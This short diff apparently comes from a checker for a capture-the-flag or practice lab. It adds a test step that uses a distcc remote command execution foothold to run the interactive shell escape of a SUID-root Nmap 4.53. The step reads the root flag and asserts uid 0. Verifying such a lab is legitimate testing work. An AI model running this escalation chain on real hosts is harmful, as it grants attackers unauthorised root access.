@@ -67,7 +67,13 @@ def check_distcc(flags: dict[str, str]) -> None:
     assert flags["user"] in output, f"DistCC User Flag missing: {output!r}"
     assert "0:0:4755" in output, f"Original Nmap SUID root mode is missing: {output!r}"
     assert "Nmap version 4.53" in output, f"Expected original Nmap 4.53 binary: {output!r}"
-    print("[PASS] DistCC remote command execution as daemon; User Flag and Nmap 4.53 SUID binary verified")
+
+    root_output = distcc_exec(
+        'printf "\\041id\\n\\041cat /root/root.txt\\nq\\n" | /usr/local/nmap/bin/nmap --interactive'
+    )
+    assert "uid=0(root)" in root_output, f"Nmap SUID interactive escape did not become root: {root_output!r}"
+    assert flags["root"] in root_output, f"Nmap SUID path did not retrieve Root Flag: {root_output!r}"
+    print("[PASS] DistCC daemon foothold -> Nmap 4.53 SUID interactive root; User and Root Flags retrieved")
 
 
 def check_manifest_and_challenge() -> dict[str, str]:
